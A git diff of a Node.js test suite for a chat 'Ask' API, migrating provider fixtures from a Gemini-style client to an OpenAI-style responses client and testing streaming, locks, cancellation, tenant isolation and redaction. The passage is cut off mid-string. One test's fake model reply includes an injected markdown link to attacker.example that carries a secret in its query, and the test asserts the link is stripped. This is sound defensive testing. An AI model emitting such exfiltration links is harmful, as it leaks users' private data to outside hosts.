@@ -1,3 +1,6 @@
+import { ui } from "../public/locales/ui.js";
+import { responseEvents } from './helpers/responses-fixture.js';
+import { createAskResponsesService } from '../src/services/ai/ask-responses.js';
 import test from 'node:test';
 import assert from 'node:assert/strict';
 import fs from 'node:fs/promises';
@@ -7,21 +10,22 @@ import { randomUUID } from 'node:crypto';
 import express from 'express';
 import { createAskHandler, createAskCancelHandler } from '../src/http/ask-handler.js';
 import { createAskRunManager } from '../src/services/ai/ask-run-manager.js';
-import { createAskService } from '../src/services/ai/ask-service.js';
 import { sanitizeAskGroundingMetadata } from '../src/services/ai/ask-grounding.js';
 import { createAskExecutionGuard } from '../src/http/ask-execution-guard.js';
-import { createCapabilityRouter, askRequestSchema } from '../src/http/capability-router.js';
+import { askRequestSchema } from '../src/http/ask-request.js';
 import { AiPolicy, createReplayResourceCheck } from '../src/services/security/ai-policy.js';
 import { PrivacyPolicy } from '../src/services/security/privacy-policy.js';
 import { configureProviderPolicy, wrapProvider } from '../src/services/security/provider-policy.js';
 import { FileChatRepository } from '../src/repositories/file-chat-repository.js';
 import { GUEST_RESTRICTION_NOTICES } from '../src/services/ai/prompts.js';
-import { createPluginRegistry } from '../src/services/plugins/registry.js';
 import { acquireOwnerExecutionLease } from '../src/services/security/owner-execution-lease.js';
 import { MAX_GROUNDED_CHAT_RETENTION_MS } from '../src/services/ai/grounded-chat-retention.js';
 
 const sse = text => text.split(/\r?\n\r?\n/).filter(line => line.startsWith('data: ')).map(line => JSON.parse(line.slice(6)));
-const deferred = () => { let resolve; const promise = new Promise(done => { resolve = done; }); return { promise, resolve }; };
+/** @returns {PromiseWithResolvers<void>} */
+function deferred() {
+  return Promise.withResolvers();
+}
 class RedisFixture {
   isReady = true;
   values = new Map();
@@ -79,7 +83,7 @@ class RedisFixture {
     throw new Error('Unexpected fixture Redis operation');
   }
 }
-async function fixture(t, { redis = null, limits, parallel = false, env = {} } = {}) {
+async function fixture(t, { redis = null, limits = undefined, parallel = false, env = {} } = {}) {
   const directory = await fs.mkdtemp(path.join(os.tmpdir(), 'helmer-ask-http-'));
   t.after(() => fs.rm(directory, { recursive: true, force: true }));
   const ownerA = randomUUID(), ownerB = randomUUID();
@@ -90,8 +94,8 @@ async function fixture(t, { redis = null, limits, parallel = false, env = {} } =
   let releaseCount = 0, strategyOwner = ownerA, backgroundOwner = null;
   const strategyId = randomUUID(), taskId = randomUUID();
   const f = { ownerA, ownerB, users, strategyId, taskId, chatRepository, learning, telemetry, calls,
-    response: async () => ({ text: 'Tam cavab.', candidates: [{}] }),
-    stream: async function* () { yield await f.response(); },
+    response: async () => ({ text: 'Tam cavab.' }),
+    stream: async function* (_params) { yield await f.response(); },
     releases: () => releaseCount, setStrategyOwner: value => { strategyOwner = value; },
     setBackgroundOwner: value => { backgroundOwner = value; },
   };
@@ -104,10 +108,10 @@ async function fixture(t, { redis = null, limits, parallel = false, env = {} } =
     return async () => { releaseCount++; await release(); };
   } });
   t.after(() => configureProviderPolicy(undefined));
-  const client = wrapProvider({ models: {
-    generateContent: async params => { calls.push(params); return f.response(params); },
-    generateContentStream: async params => { calls.push(params); return f.stream(params); },
-  } }, 'gemini');
+  const client = wrapProvider({ responses: { create: async (params, { signal }) => {
+    calls.push(params);
+    return responseEvents(params, f.stream({ ...params, signal }));
+  } } }, 'openai');
   const strategyRepository = { getById: async (id, owner) => id === strategyId && owner === strategyOwner ? { id, ownerId: owner, title: 'Private strategy', strategy: { secret: 'Tenant strategy', ...f.strategy } } : null };
   f.strategyRepository = strategyRepository;
   const plannerRepository = { list: async owner => owner === ownerA ? [{ id: taskId, ownerId: owner, text: 'Private task' }] : [] };
@@ -140,16 +144,13 @@ async function fixture(t, { redis = null, limits, parallel = false, env = {} } =
   const guards = Array.from({ length: 2 }, () => createAskExecutionGuard({
     redis, allowGuest: true, allowParallelChats: parallel, hasActiveJobForOwner: owner => owner === backgroundOwner,
   }));
-  app.use('/api/ask', (req, res, next) => guards[req.get('X-Test-Replica') === '2' ? 1 : 0](req, res, next), createCapabilityRouter({
-    allowGuestChat: true, registry: createPluginRegistry(),
-    chats: chatRepository, artifacts: { get: async () => null }, strategies: strategyRepository, planner: plannerRepository,
-  }));
+  app.use('/api/ask', (req, res, next) => guards[req.get('X-Test-Replica') === '2' ? 1 : 0](req, res, next));
   app.post('/api/ask', createAskHandler({
     configured: () => true, chatRepository, strategyRepository, plannerRepository, researchService: {}, limits,
     learningLoop: { createInteractionId: randomUUID, recordInteraction: async data => { learning.push(data); }, recordSignal: async () => {} },
     telemetryService: { trackAskQuery: async data => { telemetry.push(data); } },
     sanitizeGroundingMetadata: sanitizeAskGroundingMetadata,
-    generateAsk: createAskService({ getClient: () => client }),
+    generateAsk: createAskResponsesService({ getClient: () => client }),
     askRunManager,
   }));
   const server = app.listen(0, '127.0.0.1'); await new Promise(resolve => server.once('listening', resolve));
@@ -233,8 +234,8 @@ test('Ask HTTP: SSE persists a tenant-sharded chat, private logging is redacted,
   ] });
   assert.equal(next.status, 200); await next.json();
   assert.match(next.headers.get('cache-control'), /private, no-store/);
-  assert.ok(!JSON.stringify(f.calls.at(-1).contents).includes('FORGED HISTORY'));
-  assert.ok(JSON.stringify(f.calls.at(-1).contents).includes('Tam cavab.'));
+  assert.ok(!JSON.stringify(f.calls.at(-1).input).includes('FORGED HISTORY'));
+  assert.ok(JSON.stringify(f.calls.at(-1).input).includes('Tam cavab.'));
   assert.ok(f.learning.every(item => item.onlyNecessaryData && item.userPrompt === '[Zəruri əməliyyat qeydi - Məzmun ötürülmür]' && item.modelResponse === '[Zəruri əməliyyat qeydi - Məzmun ötürülmür]'));
   assert.ok(f.telemetry.every(item => item.onlyNecessaryData && item.querySnippet === ''));
 });
@@ -258,7 +259,7 @@ test('Ask with inherited strategy context stops when the strategy is removed dur
   });
   f.response = async () => {
     f.setStrategyOwner(null);
-    return { text: 'Result from the removed strategy', candidates: [{}] };
+    return { text: 'Result from the removed strategy' };
   };
   const response = await f.ask({ chatId: chat.id });
   assert.equal(response.status, 403);
@@ -280,7 +281,7 @@ test('Ask HTTP blocks a grounded Build strategy before model use or logging', as
 test('Ask HTTP: explicit Web with High and TXT context requires verified sources and saves grounding', async t => {
   const f = await fixture(t);
   const input = {
-    stream: true, thinkingLevel: 'high', pluginIds: ['web'],
+    stream: true, thinkingLevel: 'high', requireWebSearch: true,
     messages: [{ role: 'user', content: 'Compare the two options', file: {
       name: 'context.txt', size: 13, type: 'text/plain', textContent: 'pilot marker',
     } }],
@@ -289,27 +290,24 @@ test('Ask HTTP: explicit Web with High and TXT context requires verified sources
   assert.equal(missing.at(-1).code, 'GROUNDING_UNAVAILABLE');
   assert.ok(!missing.some(event => event.chunk || event.done));
   assert.equal((await f.chatRepository.list(f.ownerA)).length, 0);
-  f.response = async () => ({ text: 'Grounded comparison.', candidates: [{ groundingMetadata: {
-    groundingChunks: [{ web: { uri: 'https://example.com/market', title: 'Market data' } }],
-    webSearchQueries: ['market data'],
-  } }] });
+  f.response = async () => ({ text: 'Grounded comparison.', links: [{ url: 'https://example.com/market', title: 'Market data' }] });
   const events = sse(await (await f.ask(input)).text());
   const final = events.at(-1);
   assert.equal(final.done, true);
-  assert.deepEqual(f.calls.at(-1).config.tools, [{ googleSearch: {} }]);
-  assert.equal(f.calls.at(-1).config.thinkingConfig.thinkingLevel, 'HIGH');
-  assert.match(JSON.stringify(f.calls.at(-1).contents), /pilot marker/);
-  assert.deepEqual(final.groundingMetadata.webSearchQueries, ['market data']);
+  assert.equal(f.calls.at(-1).tools[0].type, 'web_search');
+  assert.equal(f.calls.at(-1).reasoning.effort, 'high');
+  assert.match(JSON.stringify(f.calls.at(-1).input), /pilot marker/);
+  assert.equal(final.groundingMetadata.groundingChunks[0].web.uri, 'https://example.com/market');
+  assert.deepEqual(final.groundingMetadata.webSearchQueries, []);
   const stored = await f.chatRepository.getById(final.chatId, f.ownerA);
-  assert.deepEqual(stored.messages.at(-2).pluginIds, ['web']);
   assert.deepEqual(stored.messages.at(-1).groundingMetadata, final.groundingMetadata);
 });
 
 test('Ask HTTP: a timed-out stream releases both Redis locks and permits safe same-key retry', async t => {
   const redis = new RedisFixture();
   const f = await fixture(t, { redis, parallel: true, limits: { requestTimeoutMs: 120 } });
-  f.stream = async function* ({ config }) {
-    if (!config.abortSignal.aborted) await new Promise(resolve => config.abortSignal.addEventListener('abort', resolve, { once: true }));
+  f.stream = async function* ({ signal }) {
+    if (!signal.aborted) await new Promise(resolve => signal.addEventListener('abort', resolve, { once: true }));
   };
   const options = { headers: { 'Idempotency-Key': randomUUID() } };
   const events = sse(await (await f.ask({ stream: true }, f.ownerA, options)).text());
@@ -362,13 +360,13 @@ test('Ask HTTP: guest restrictions remain enforced, daily CTA/exhaustion removed
 
 test('Ask HTTP: first text arrives while generation is pending, concurrent same-owner request is denied, explicit Stop cancels lease and saves nothing; cross-tenant cancel rejected', async t => {
   const f = await fixture(t), gate = deferred(), cancelled = deferred();
-  f.stream = async function* ({ config }) {
+  f.stream = async function* ({ signal }) {
     yield { text: 'First words' }; gate.resolve();
     await new Promise(resolve => {
-      if (config.abortSignal.aborted) resolve();
-      else config.abortSignal.addEventListener('abort', resolve, { once: true });
+      if (signal.aborted) resolve();
+      else signal.addEventListener('abort', resolve, { once: true });
     });
-    cancelled.resolve(); config.abortSignal.throwIfAborted();
+    cancelled.resolve(); signal.throwIfAborted();
   };
   const controller = new AbortController();
   const response = await f.ask({ stream: true }, f.ownerA, { signal: controller.signal });
@@ -387,6 +385,16 @@ test('Ask HTTP: first text arrives while generation is pending, concurrent same-
   controller.abort(); await reader.cancel().catch(() => {}); await cancelled.promise;
   for (let i = 0; i < 40 && f.releases() === 0; i++) await new Promise(resolve => setTimeout(resolve, 10));
   assert.equal(f.releases(), 1); assert.equal((await f.chatRepository.list(f.ownerA)).length, 0);
+  const messages = [{ role: 'user', content: 'Biznes plan hazırla və PDF sənədi kimi təqdim et.' }, { role: 'user', content: '??' }];
+  assert.equal((await f.ask({ messages, chatId, chatRevision: 1 })).status, 404);
+  f.stream = async function* () { yield { text: 'Planın mətnini burada hazırlaya bilərəm.' }; };
+  const next = await f.ask({ messages, stream: true });
+  assert.equal(next.status, 200);
+  const result = sse(await next.text()).at(-1);
+  assert.equal(result.done, true);
+  assert.notEqual(result.chatId, chatId);
+  assert.deepEqual(result.chat.messages.slice(0, 2).map(m => m.content), messages.map(m => m.content));
+  assert.equal(result.reply, 'Planın mətnini burada hazırlaya bilərəm.');
 });
 
 test('Ask HTTP: resource revocation during a stream blocks the next chunk and persistence', async t => {
@@ -411,8 +419,8 @@ test('Ask HTTP: rolling rate replaces the parallel cap across replica guards, wi
   const firstGate = deferred(), secondGate = deferred();
   const firstStarted = deferred(), secondStarted = deferred();
   t.after(() => { firstGate.resolve(); secondGate.resolve(); });
-  f.stream = async function* ({ contents }) {
-    const isFirst = contents.at(-1).parts.some(part => part.text === 'First chat');
+  f.stream = async function* ({ input }) {
+    const isFirst = input.at(-1).content.some(part => part.text === 'First chat');
     const gate = isFirst ? firstGate : secondGate;
     (isFirst ? firstStarted : secondStarted).resolve();
     yield { text: 'Started' };
@@ -470,7 +478,7 @@ test('Ask HTTP: raw provider errors and unknown codes never reach client or tele
   for (const stream of [false, true]) {
     const response = await f.ask({ stream });
     const text = await response.text();
-    assert.ok(!text.includes('SECRET')); assert.ok(!text.includes('/private')); assert.match(text, /ASK_ERROR/);
+    assert.ok(!text.includes('SECRET')); assert.ok(!text.includes('/private')); assert.match(text, /AI_PROVIDER_CONFIG_ERROR/);
   }
   assert.ok(!JSON.stringify(f.telemetry).includes('SECRET'));
 });
@@ -482,13 +490,13 @@ test('Ask HTTP: uploads survive follow-up as owner-scoped references and explici
   }] });
   assert.equal(first.status, 200);
   const data = await first.json();
-  assert.equal(f.calls[0].config.thinkingConfig.thinkingLevel, 'HIGH');
+  assert.equal(f.calls[0].reasoning.effort, 'high');
   const storedFile = data.chat.messages[0].file;
   assert.ok(storedFile.fileId); assert.equal(storedFile.textContent, undefined); assert.equal(storedFile.data, undefined);
   const followup = await f.ask({ chatId: data.chatId, chatRevision: data.chatRevision, messages: [{ role: 'user', content: 'Explain the same file' }] });
   assert.equal(followup.status, 200); await followup.json();
-  assert.ok(JSON.stringify(f.calls.at(-1).contents).includes('PRIVATE_FILE_TEXT'));
-  assert.equal(f.calls.at(-1).config.cachedContent, undefined);
+  assert.ok(JSON.stringify(f.calls.at(-1).input).includes('PRIVATE_FILE_TEXT'));
+  assert.equal(f.calls.at(-1).cachedContent, undefined);
 });
 
 test('Ask HTTP: persistence failure never sends done or raw storage errors', async t => {
@@ -614,15 +622,15 @@ test('Ask HTTP: skips strategy provenance reads on plain Ask while enforcing the
   assert.ok(provenanceCalls >= 1);
 });
 
-test('Ask HTTP: routes to gemini-4-hydrogen with low, medium, high thinking and rejects xhigh with 400 VALIDATION_ERROR', async t => {
+test('Ask HTTP: routes to gpt-6.1-terra with low, medium, high thinking and rejects xhigh with 400 VALIDATION_ERROR', async t => {
   const f = await fixture(t), guest = 'guest_fixture';
   for (const level of ['low', 'medium', 'high']) {
     const response = await f.ask({ stream: false, thinkingLevel: level });
     assert.equal(response.status, 200);
     const body = await response.json();
-    assert.equal(body.model, 'gemini-4-hydrogen');
-    assert.equal(f.calls.at(-1).model, 'gemini-4-hydrogen');
-    assert.deepEqual(f.calls.at(-1).config.thinkingConfig, { thinkingLevel: level.toUpperCase() });
+    assert.equal(body.model, 'gpt-6.1-terra');
+    assert.equal(f.calls.at(-1).model, 'gpt-6.1-terra');
+    assert.deepEqual(f.calls.at(-1).reasoning, { effort: level });
   }
   const callsBeforeXhigh = f.calls.length;
   const authXhigh = await f.ask({ stream: false, thinkingLevel: 'xhigh' });
@@ -649,6 +657,7 @@ test('Ask HTTP: authenticated SSE flushes headers before generateAsk resolves, r
   const readAllDeferred = deferred();
   const provenanceDeferred = deferred();
   const started = [];
+  /** @type {{enableSearch: boolean, requireGrounding: boolean} | null} */
   let capturedGenerateArgs = null;
 
   const app = express();
@@ -689,21 +698,13 @@ test('Ask HTTP: authenticated SSE flushes headers before generateAsk resolves, r
     },
   };
 
-  app.use('/api/ask', createCapabilityRouter({
-    allowGuestChat: false,
-    registry: createPluginRegistry(),
-    chats: f.chatRepository,
-    artifacts: { get: async () => null },
-    strategies: strategyRepository,
-    planner: plannerRepository,
-  }));
   app.post('/api/ask', createAskHandler({
     configured: () => true,
     chatRepository: f.chatRepository,
     strategyRepository,
     plannerRepository,
     researchService: {},
-    decisionRouter,
+    ...{ decisionRouter },
     learningLoop: { createInteractionId: randomUUID, recordInteraction: async () => {}, recordSignal: async () => {} },
     telemetryService: { trackAskQuery: async () => {} },
     sanitizeGroundingMetadata: sanitizeAskGroundingMetadata,
@@ -711,7 +712,7 @@ test('Ask HTTP: authenticated SSE flushes headers before generateAsk resolves, r
       started.push('generateAsk');
       capturedGenerateArgs = args;
       await generateDeferred.promise;
-      return { text: 'Parallel reply.', model: 'gemini-4-hydrogen', provider: 'google', usage: { inputTokens: 5, outputTokens: 5 } };
+      return { text: 'Parallel reply.', model: 'gpt-6.1-terra', provider: 'openai', usage: { inputTokens: 5, outputTokens: 5 } };
     },
   }));
 
@@ -753,24 +754,13 @@ test('Ask HTTP: authenticated SSE flushes headers before generateAsk resolves, r
   assert.equal(events.at(-1).reply, 'Parallel reply.');
 });
 
-test('createAskService deduplicates identical groundingMetadata emissions across streamed chunks', async () => {
-  const repeatedGrounding = {
-    groundingChunks: [{ web: { uri: 'https://cbar.az/rates', title: 'CBAR' } }],
-    webSearchQueries: ['cbar usd rate'],
-  };
+test('createAskResponsesService deduplicates identical groundingMetadata emissions across streamed chunks', async () => {
   const emittedGrounding = [];
-  const ask = createAskService({
-    getClient: () => ({
-      models: {
-        generateContentStream: async function* () {
-          yield { text: 'Part 1 ', candidates: [{ groundingMetadata: repeatedGrounding }] };
-          yield { text: 'Part 2 ', candidates: [{ groundingMetadata: repeatedGrounding }] };
-          yield { text: 'Part 3', candidates: [{ groundingMetadata: repeatedGrounding }] };
-        },
-      },
-    }),
+  const links = [{ url: 'https://cbar.az/rates', title: 'CBAR' }];
+  const ask = createAskResponsesService({
+    getClient: () => ({ responses: { create: async params =>
+      responseEvents(params, ['Part 1 ', 'Part 2 ', 'Part 3'].map(text => ({ text, links }))) } }),
   });
-
   const result = await ask({
     messages: [{ role: 'user', content: 'CBAR rate?' }],
     enableSearch: true,
@@ -781,10 +771,8 @@ test('createAskService deduplicates identical groundingMetadata emissions across
   });
 
   assert.equal(result.text, 'Part 1 Part 2 Part 3');
-  assert.equal(emittedGrounding.length, 3);
+  assert.equal(emittedGrounding.length, 1);
   assert.equal(emittedGrounding[0]?.groundingChunks?.length, 1);
-  assert.equal(emittedGrounding[1], null);
-  assert.equal(emittedGrounding[2], null);
 });
 
 test('Ask referenceContext forwards XML-wrapped strategy and task blocks without double JSON serialization', async (t) => {
@@ -833,13 +821,12 @@ test('Ask referenceContext forwards XML-wrapped strategy and task blocks without
     strategyRepository,
     plannerRepository,
     researchService: {},
-    decisionRouter: { routeAsk: async () => ({ useSearch: false, reason: 'SKIP', latencyMs: 1, model: 'test' }) },
     learningLoop: { createInteractionId: randomUUID, recordInteraction: async () => {}, recordSignal: async () => {} },
     telemetryService: { trackAskQuery: async () => {} },
     sanitizeGroundingMetadata: sanitizeAskGroundingMetadata,
     generateAsk: async (payload) => {
       captured.push(payload.referenceContext);
-      return { text: 'OK', model: 'gemini-4-hydrogen', provider: 'google', usage: { inputTokens: 5, outputTokens: 2 } };
+      return { text: 'OK', model: 'gpt-6.1-terra', provider: 'openai', usage: { inputTokens: 5, outputTokens: 2 } };
     },
   }));
 
@@ -864,72 +851,6 @@ test('Ask referenceContext forwards XML-wrapped strategy and task blocks without
   assert.ok(!captured[0].startsWith('{"strategy":'));
 });
 
-test('createCapabilityRouter returns 400 FILE_CONTEXT_EXPIRED when hydrated file has neither data nor textContent', async (t) => {
-  const ownerId = 'cap-expired-user';
-  const user = {
-    id: ownerId,
-    email: 'user@example.com',
-    status: 'active',
-    emailVerifiedAt: '2026-01-01T00:00:00.000Z',
-    authVersion: 1,
-    privacyEpoch: 1,
-    settings: { modelImprovement: true },
-  };
-  const chatId = randomUUID();
-  const expiredFileId = `gfc_${randomUUID()}`;
-
-  const chats = {
-    getById: async () => ({
-      id: chatId,
-      ownerId,
-      revision: 1,
-      messages: [{ role: 'user', content: 'Old', file: { fileId: expiredFileId, name: 'old.csv', size: 100, type: 'text/csv' } }],
-    }),
-  };
-
-  const registry = createPluginRegistry();
-  const app = express();
-  app.use(express.json());
-  app.use((req, _res, next) => {
-    req.ownerId = ownerId;
-    req.user = user;
-    req.auth = { user };
-    next();
-  });
-  app.use(new PrivacyPolicy({ findById: async () => user }).middleware());
-  app.use('/api/ask', createCapabilityRouter({
-    registry,
-    workflow: { execute: async () => { throw new Error('Should not execute'); } },
-    artifacts: {},
-    chats,
-    strategies: { getById: async () => null },
-    planner: { list: async () => [] },
-    hydrateFile: async (file) => file,
-  }));
-
-  const server = app.listen(0, '127.0.0.1');
-  await new Promise(resolve => server.once('listening', resolve));
-  t.after(() => new Promise(resolve => { server.close(resolve); server.closeAllConnections(); }));
-
-  const res = await fetch(`http://127.0.0.1:${server.address().port}/api/ask`, {
-    method: 'POST',
-    headers: { 'Content-Type': 'application/json', 'Idempotency-Key': randomUUID() },
-    body: JSON.stringify({
-      chatId,
-      chatRevision: 1,
-      pluginIds: ['pdf'],
-      messages: [
-        { role: 'user', content: 'Old', file: { fileId: expiredFileId, name: 'old.csv', size: 100, type: 'text/csv' } },
-        { role: 'user', content: 'Export this file to PDF' },
-      ],
-    }),
-  });
-
-  assert.equal(res.status, 400);
-  const body = await res.json();
-  assert.equal(body.code, 'FILE_CONTEXT_EXPIRED');
-  assert.equal(body.retryable, false);
-});
 
 test('Ask handler forwards personalizationContext separately from referenceContext when personalIntelligence is enabled', async (t) => {
   const tmpDir = await fs.mkdtemp(path.join(os.tmpdir(), 'helmer-ask-pi-'));
@@ -972,13 +893,12 @@ test('Ask handler forwards personalizationContext separately from referenceConte
     strategyRepository: { getById: async () => null },
     plannerRepository: { list: async () => [] },
     researchService: {},
-    decisionRouter: { routeAsk: async () => ({ enableSearch: false, requireGrounding: false, routerSource: 'fast_path', latencyMs: 0 }) },
     learningLoop: { createInteractionId: randomUUID, recordInteraction: async () => {}, recordSignal: async () => {} },
     telemetryService: { trackAskQuery: async () => {} },
     sanitizeGroundingMetadata: sanitizeAskGroundingMetadata,
     generateAsk: async (payload) => {
       captured.push(payload);
-      return { text: 'OK', model: 'gemini-4-hydrogen', provider: 'google', usage: { inputTokens: 5, outputTokens: 2 } };
+      return { text: 'OK', model: 'gpt-6.1-terra', provider: 'openai', usage: { inputTokens: 5, outputTokens: 2 } };
     },
   }));
 
@@ -990,7 +910,7 @@ test('Ask handler forwards personalizationContext separately from referenceConte
     method: 'POST',
     headers: { 'Content-Type': 'application/json', 'Idempotency-Key': randomUUID() },
     body: JSON.stringify({
-      messages: [{ role: 'user', content: 'Instagram kampaniya planı yaz' }],
+      messages: [{ role: 'user', content: 'NovaPay üçün Instagram kampaniya planı yaz' }],
     }),
   });
 
@@ -1002,7 +922,7 @@ test('Ask handler forwards personalizationContext separately from referenceConte
   assert.match(captured[0].personalizationContext, /Həmişə AZN büdcə ilə cavab ver\./);
 });
 
-test('Ask handler skips personalization on irrelevant messages and avoids cross-chat readAll on follow-up turns', async (t) => {
+test('Ask handler minimizes personalization on irrelevant messages and avoids cross-chat readAll on follow-up turns', async (t) => {
   const tmpDir = await fs.mkdtemp(path.join(os.tmpdir(), 'helmer-ask-pi-opt-'));
   t.after(() => fs.rm(tmpDir, { recursive: true, force: true }));
 
@@ -1033,7 +953,7 @@ test('Ask handler skips personalization on irrelevant messages and avoids cross-
     messages: [{ role: 'user', content: 'NovaPay əvvəlki FinTech kampaniyası' }],
   });
   const chatRepository = {
-    getById: (...args) => baseChatRepo.getById(...args),
+    getById: (id, ownerId, options) => baseChatRepo.getById(id, ownerId, options),
     saveChat: (...args) => baseChatRepo.saveChat(...args),
     readAll: async (...args) => {
       readAllCount++;
@@ -1061,7 +981,7 @@ test('Ask handler skips personalization on irrelevant messages and avoids cross-
     sanitizeGroundingMetadata: sanitizeAskGroundingMetadata,
     generateAsk: async (payload) => {
       captured.push(payload);
-      return { text: 'OK', model: 'gemini-4-hydrogen', provider: 'google', usage: { inputTokens: 5, outputTokens: 2 } };
+      return { text: 'OK', model: 'gpt-6.1-terra', provider: 'openai', usage: { inputTokens: 5, outputTokens: 2 } };
     },
   }));
 
@@ -1070,7 +990,7 @@ test('Ask handler skips personalization on irrelevant messages and avoids cross-
   t.after(() => new Promise(resolve => { server.close(resolve); server.closeAllConnections(); }));
   const baseUrl = `http://127.0.0.1:${server.address().port}`;
 
-  // 1. Irrelevant message on a new chat -> 0 readAll, no personalizationContext
+  // 1. Irrelevant message on a new chat -> 0 readAll, no unrelated profile
   const irrelevantRes = await fetch(`${baseUrl}/api/ask`, {
     method: 'POST',
     headers: { 'Content-Type': 'application/json', 'Idempotency-Key': randomUUID() },
@@ -1078,13 +998,14 @@ test('Ask handler skips personalization on irrelevant messages and avoids cross-
   });
   assert.equal(irrelevantRes.status, 200);
   assert.equal(readAllCount, 0);
-  assert.equal(captured[0].personalizationContext, undefined);
+  assert.doesNotMatch(captured[0].personalizationContext, /NovaPay/);
+  assert.match(captured[0].personalizationContext, /Həmişə AZN/);
 
   // 2. Relevant new chat -> creates chat and loads cross-chat context once
   const firstTurnRes = await fetch(`${baseUrl}/api/ask`, {
     method: 'POST',
     headers: { 'Content-Type': 'application/json', 'Idempotency-Key': randomUUID() },
-    body: JSON.stringify({ messages: [{ role: 'user', content: 'FinTech kampaniya büdcəsini planla' }] }),
+    body: JSON.stringify({ messages: [{ role: 'user', content: 'NovaPay FinTech kampaniya büdcəsini planla' }] }),
   });
   assert.equal(firstTurnRes.status, 200);
   const firstTurnBody = await firstTurnRes.json();
@@ -1103,7 +1024,7 @@ test('Ask handler skips personalization on irrelevant messages and avoids cross-
   });
   assert.equal(followupRes.status, 200);
   assert.equal(readAllCount, 1);
-  assert.match(captured[2].personalizationContext, /NovaPay/);
+  assert.doesNotMatch(captured[2].personalizationContext, /NovaPay/);
   assert.match(captured[2].personalizationContext, /Həmişə AZN büdcə ilə cavab ver\./);
 });
 
@@ -1142,14 +1063,14 @@ test('Ask post-abort immediate resend awaits/retries release instead of returnin
 
   const providerEntered = deferred();
   const waitStop = deferred();
-  f.stream = async function* ({ config }) {
+  f.stream = async function* ({ signal }) {
     providerEntered.resolve();
     await new Promise(resolve => {
-      if (config.abortSignal?.aborted) return resolve();
-      config.abortSignal?.addEventListener('abort', resolve, { once: true });
+      if (signal?.aborted) return resolve();
+      signal?.addEventListener('abort', resolve, { once: true });
       waitStop.promise.then(resolve);
     });
-    yield { text: 'Dayandırıldı', candidates: [{}] };
+    yield { text: 'Dayandırıldı' };
   };
 
   const abort1 = new AbortController();
@@ -1159,7 +1080,7 @@ test('Ask post-abort immediate resend awaits/retries release instead of returnin
   abort1.abort();
   await req1.catch(() => null);
 
-  f.stream = async function* () { yield { text: 'Yenilənmiş cavab.', candidates: [{}] }; };
+  f.stream = async function* () { yield { text: 'Yenilənmiş cavab.' }; };
   const resend = await f.ask({ chatId: initialChat.id, chatRevision: 1, stream: true }, f.ownerA, {
     headers: { 'X-Test-Replica': '2' },
   });
@@ -1181,10 +1102,10 @@ test('Ask mid-stream REVISION_CONFLICT returns current revision and marks idempo
   const firstChunkSent = deferred();
   const releaseSecondChunk = deferred();
   f.stream = async function* () {
-    yield { text: 'Birinci hissə ', candidates: [{}] };
+    yield { text: 'Birinci hissə ' };
     firstChunkSent.resolve();
     await releaseSecondChunk.promise;
-    yield { text: 'ikinci hissə.', candidates: [{}] };
+    yield { text: 'ikinci hissə.' };
   };
 
   const idempotencyKey = `retry-rev-conflict-${randomUUID()}`;
@@ -1223,10 +1144,10 @@ test('Passive client disconnect (page refresh / tab close) completes Ask in back
   t.after(() => finishGeneration.resolve());
 
   f.stream = async function* () {
-    yield { text: 'Birinci hissə — ', candidates: [{}] };
+    yield { text: 'Birinci hissə — ' };
     firstChunk.resolve();
     await finishGeneration.promise;
-    yield { text: 'tam arxa plan cavabı.', candidates: [{}] };
+    yield { text: 'tam arxa plan cavabı.' };
   };
 
   const controller = new AbortController();
@@ -1298,7 +1219,7 @@ test('Passive client disconnect (page refresh / tab close) completes Ask in back
   assert.equal(JSON.parse(idempEntry[1]).state, 'completed');
 
   // Follow-up turn on the recovered chat succeeds immediately without leftover lock
-  f.stream = async function* () { yield { text: 'Növbəti sual cavabı.', candidates: [{}] }; };
+  f.stream = async function* () { yield { text: 'Növbəti sual cavabı.' }; };
   const followUp = await f.ask({
     chatId: allocatedChatId,
     chatRevision: recovered.chat.revision,
@@ -1338,15 +1259,15 @@ test('Cross-replica POST /api/ask/cancel aborts detached background Ask via Redi
   // 2. Run on Replica 1 -> disconnect client passively -> explicitly cancel via Replica 2
   const entered = deferred();
   const abortedOnReplica1 = deferred();
-  f.stream = async function* ({ config }) {
-    yield { text: 'Başladı...', candidates: [{}] };
+  f.stream = async function* ({ signal }) {
+    yield { text: 'Başladı...' };
     entered.resolve();
     await new Promise(resolve => {
-      if (config.abortSignal.aborted) resolve();
-      else config.abortSignal.addEventListener('abort', resolve, { once: true });
+      if (signal.aborted) resolve();
+      else signal.addEventListener('abort', resolve, { once: true });
     });
     abortedOnReplica1.resolve();
-    config.abortSignal.throwIfAborted();
+    signal.throwIfAborted();
   };
 
   const tcpAbort = new AbortController();
@@ -1399,15 +1320,10 @@ test('Ask HTTP: blocks multi-file textContent quota bypass, rejects binary exten
 
   f.response = async () => ({
     text: 'Verified [Market Report](https://example.com/market) and [Root](https://example.com), injected [Exfil](https://attacker.example/collect?secret=PRIVATE) and [SameHostExfil](https://example.com/collect?secret=PRIVATE).',
-    candidates: [{
-      groundingMetadata: {
-        groundingChunks: [{ web: { uri: 'https://example.com/market', title: 'Market Report' } }],
-        webSearchQueries: ['market report'],
-      },
-    }],
+    links: [{ url: 'https://example.com/market', title: 'Market Report' }],
   });
   const groundedRes = await f.ask({
-    pluginIds: ['web'],
+    requireWebSearch: true,
     messages: [{ role: 'user', content: 'Check current market report' }],
   });
   assert.equal(groundedRes.status, 200);
@@ -1417,4 +1333,50 @@ test('Ask HTTP: blocks multi-file textContent quota bypass, rejects binary exten
   assert.doesNotMatch(body.reply, /attacker\.example/);
   assert.doesNotMatch(body.reply, /collect\?secret=/);
   assert.match(body.reply, /injected Exfil and SameHostExfil\./);
+});
+
+test('retired stored Ask selections cannot upgrade or invoke a provider', async t => {
+  const f = await fixture(t);
+  for (const model of ['gemini-2.5-flash', 'gemini-2.5-pro', 'gpt-4o-mini', 'gpt-5.6-terra', 'gpt-6.1-sol', 'gemini-3.8-flash', 'gemini-3.5-flash-lite', 'gemini-4-hydrogen', 'gpt-5.6-luna']) {
+    const result = await f.ask({ model });
+    assert.equal(result.status, 400);
+    assert.equal((await result.json()).code, 'VALIDATION_ERROR');
+  }
+  assert.equal(f.calls.length, 0);
+});
+
+test("Ask commits file options and ends the stream without dispatching search or a model", async t => {
+  const f = await fixture(t);
+  for (const [lang, content] of Object.entries({
+    az: "Premium avtomobil detailing mərkəzi üçün 30 000 AZN büdcəli biznes plan hazırla və PDF sənədi kimi təqdim et. Sənəddə üz qabığı, maliyyə cədvəlləri, gəlir və xərc proqnozları, risk analizi və 90 günlük fəaliyyət planı olsun. Azərbaycan dilində, peşəkar və minimalist dizaynda hazırla. PDF 3–5 səhifədən ibarət olsun.",
